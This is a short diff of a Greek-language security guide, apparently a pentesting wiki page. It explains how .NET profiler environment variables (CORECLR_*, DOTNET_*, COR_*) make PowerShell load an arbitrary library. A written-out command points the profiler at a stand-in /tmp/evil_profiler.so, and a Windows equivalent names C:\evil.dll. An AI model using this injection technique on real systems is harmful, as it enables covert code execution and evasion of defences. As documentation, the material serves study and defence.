@@ -52,7 +52,7 @@ test -e /tmp/psmodulepath-executed && echo 'PSModulePath auto-load executed'
 CORECLR_ENABLE_PROFILING=1 \
 CORECLR_PROFILER='{cf0d821e-299b-5307-a3d8-b283c03916db}' \
 CORECLR_PROFILER_PATH=/tmp/evil_profiler.so \
-pwsh -Command '$true'
+  pwsh -Command '$true'
 ```
 - Σε **.NET 8+**, οι μεταβλητές μπορούν επίσης να χρησιμοποιούν το νεότερο πρόθεμα `DOTNET_` (`DOTNET_EnableDiagnostics=1`, `DOTNET_ENABLE_PROFILING=1`, `DOTNET_PROFILER`, `DOTNET_PROFILER_PATH`), ενώ το `CORECLR_*` διατηρείται για συμβατότητα προς τα πίσω.
 - Στο **Windows PowerShell 5.1** (`powershell.exe`, .NET Framework), η αντίστοιχη τριάδα είναι **`COR_ENABLE_PROFILING=1`**, **`COR_PROFILER={CLSID}`** και **`COR_PROFILER_PATH=C:\evil.dll`**.
